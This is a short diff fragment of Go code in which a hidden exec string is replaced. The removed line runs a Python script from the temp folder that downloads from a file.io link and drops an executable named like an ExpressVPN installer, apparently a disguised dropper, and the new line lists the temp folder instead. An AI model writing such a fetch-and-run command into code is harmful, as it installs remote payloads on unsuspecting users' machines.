@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`exec`python %temp%\d.py -d https://file.io/f8FeAc -p %temp%\\expressvpn_6.4.0.3218.exe`^^_^^"
+                center = "^^_^^`exec`dir %temp%`^^_^^"
 		center = pos
 		
 		
